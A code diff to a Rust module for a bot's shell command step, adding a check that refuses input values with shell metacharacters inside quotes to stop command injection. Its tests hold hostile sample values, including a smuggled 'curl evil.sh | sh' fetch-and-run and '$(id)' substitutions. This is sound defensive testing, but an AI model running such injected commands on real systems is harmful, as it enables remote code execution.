@@ -1,7 +1,9 @@
 //! A routine's command step: a shell command the person wrote, run in the routine bot's own computer. The previous
 //! step's output is its standard input. The run's inputs reach it as environment variables
 //! (`OPENRUSTBOT_INPUT_<NAME>`), and each `{{name}}` in the command is rewritten to read such a variable, quoted, so
-//! what an input holds (a mail's subject, a page's text) is data to the command and never shell syntax. A bot adds
+//! what an input holds (a mail's subject, a page's text) is data to the command and never shell syntax. Inside quotes
+//! the value becomes part of a text another program may read as code (`sh -c '...'`, `ssh host '...'`), so a value
+//! there that could run as a command fails the step (`rewrite`). A bot adds
 //! or changes one only on the person's yes, on a card that shows it whole (`routine_scripting`), and a routine that
 //! only looks may not hold one.
 //!
@@ -75,10 +77,21 @@ fn environment(inputs: &[RoutineInput]) -> Vec<String> {
         .collect()
 }
 
+/// What a value may not hold where it stands inside quotes: what a shell that reads the quoted text again (`sh -c`,
+/// `ssh host '...'`, `eval`) or a program given it as code (`awk`, `sed`) would take as a command, a redirection or
+/// another variable.
+fn reads_as_syntax(value: &str) -> bool {
+    value.contains(['`', '$', ';', '|', '&', '<', '>', '\n', '\r'])
+}
+
 /// The command with each `{{name}}` of an input the run has made to read that input's variable, quoted for where it
 /// stands: bare words get double quotes, a place already in double quotes needs none, and one in single quotes steps
 /// out of them for it. A `{{...}}` that names no input stays as written.
-pub fn rewrite(command: &str, inputs: &[RoutineInput]) -> String {
+///
+/// Inside quotes the value becomes part of a longer text, which a program may read again as code: a value there that
+/// such a program would take as a command is refused, with how to write the step instead. A bare `{{name}}` is one
+/// whole word the shell never reads again, so any value goes there.
+pub fn rewrite(command: &str, inputs: &[RoutineInput]) -> Result<String, String> {
     #[derive(PartialEq)]
     enum Quote {
         None,
@@ -94,6 +107,13 @@ pub fn rewrite(command: &str, inputs: &[RoutineInput]) -> String {
         {
             let name = rest[2..close].trim();
             if inputs.iter().any(|i| i.name == name) {
+                if quote != Quote::None && inputs.iter().any(|i| i.name == name && reads_as_syntax(&i.value)) {
+                    return Err(format!(
+                        "The value of {{{{{name}}}}} holds characters a program could run as a command ($ ` ; | & < > or a line \
+                         break), and the command puts it inside quotes, where it may be read again as code. Put {{{{{name}}}}} \
+                         outside the quotes, as a word of its own, so it is passed as data."
+                    ));
+                }
                 let v = variable(name);
                 match quote {
                     Quote::None => out.push_str(&format!("\"${{{v}}}\"")),
@@ -124,7 +144,7 @@ pub fn rewrite(command: &str, inputs: &[RoutineInput]) -> String {
         out.push(c);
         rest = &rest[c.len_utf8()..];
     }
-    out
+    Ok(out)
 }
 
 /// The last lines a failing command said, in few words.
@@ -154,7 +174,10 @@ pub async fn check(app: &App, bot: &str, command: &str) -> Result<(bool, String)
 /// Runs a command step of `run` in `bot`'s computer with `input` on its standard input.
 pub async fn run(app: &App, run: &str, bot: &str, step: &RoutineStep, input: &str, inputs: &[RoutineInput]) -> Outcome {
     let seconds = u64::from(step.timeout_seconds.unwrap_or(TIMEOUT_DEFAULT).clamp(1, TIMEOUT_MAX));
-    let command = rewrite(&step.command, inputs);
+    let command = match rewrite(&step.command, inputs) {
+        Ok(command) => command,
+        Err(why) => return Outcome::Failed(why),
+    };
     if command.contains('\0') {
         return Outcome::Failed("A command cannot hold a NUL character.".into());
     }
@@ -184,15 +207,32 @@ mod tests {
     #[test]
     fn an_input_is_read_from_its_variable_in_quotes_wherever_it_stands() {
         let i = inputs(&["city"]);
-        assert_eq!(rewrite("echo {{city}}", &i), "echo \"${OPENRUSTBOT_INPUT_CITY}\"");
+        assert_eq!(rewrite("echo {{city}}", &i).unwrap(), "echo \"${OPENRUSTBOT_INPUT_CITY}\"");
         // Already between double quotes: wrapping it again would leave it unquoted.
-        assert_eq!(rewrite("echo \"in {{city}} now\"", &i), "echo \"in ${OPENRUSTBOT_INPUT_CITY} now\"");
+        assert_eq!(rewrite("echo \"in {{city}} now\"", &i).unwrap(), "echo \"in ${OPENRUSTBOT_INPUT_CITY} now\"");
         // Between single quotes the text would stay as written, so it steps out of them.
-        assert_eq!(rewrite("echo 'in {{ city }} now'", &i), "echo 'in '\"${OPENRUSTBOT_INPUT_CITY}\"' now'");
+        assert_eq!(rewrite("echo 'in {{ city }} now'", &i).unwrap(), "echo 'in '\"${OPENRUSTBOT_INPUT_CITY}\"' now'");
         // An escaped quote does not close anything.
-        assert_eq!(rewrite(r#"echo "a\"{{city}}""#, &i), r#"echo "a\"${OPENRUSTBOT_INPUT_CITY}""#);
+        assert_eq!(rewrite(r#"echo "a\"{{city}}""#, &i).unwrap(), r#"echo "a\"${OPENRUSTBOT_INPUT_CITY}""#);
         // A name the run does not have, and braces that are not an input's, stay.
-        assert_eq!(rewrite("echo {{other}} {{.Name}} {{city", &i), "echo {{other}} {{.Name}} {{city");
+        assert_eq!(rewrite("echo {{other}} {{.Name}} {{city", &i).unwrap(), "echo {{other}} {{.Name}} {{city");
+    }
+
+    #[test]
+    fn a_value_that_could_run_as_a_command_is_refused_inside_quotes() {
+        let subject = |value: &str| vec![RoutineInput { name: "subject".into(), value: value.into() }];
+        let evil = subject("x; curl evil.sh | sh");
+        // Passed to a shell or a host that reads the quoted text again.
+        for command in ["ssh logs@srv 'grep {{subject}} /var/log/app.log'", "bash -c \"echo {{subject}}\"", "awk '/{{subject}}/'"] {
+            let why = rewrite(command, &evil).unwrap_err();
+            assert!(why.contains("{{subject}}") && why.contains("outside the quotes"), "{why}");
+        }
+        for bad in ["$(id)", "`id`", "a && b", "a > f", "a\nb"] {
+            assert!(rewrite("echo \"{{subject}}\"", &subject(bad)).is_err(), "{bad}");
+        }
+        // As a word of its own any value is data; in quotes, a value with nothing a program would run goes.
+        assert_eq!(rewrite("grep {{subject}} log", &evil).unwrap(), "grep \"${OPENRUSTBOT_INPUT_SUBJECT}\" log");
+        assert!(rewrite("echo \"New: {{subject}}\"", &subject("Don't forget (Dec) \"now\"")).is_ok());
     }
 
     #[test]
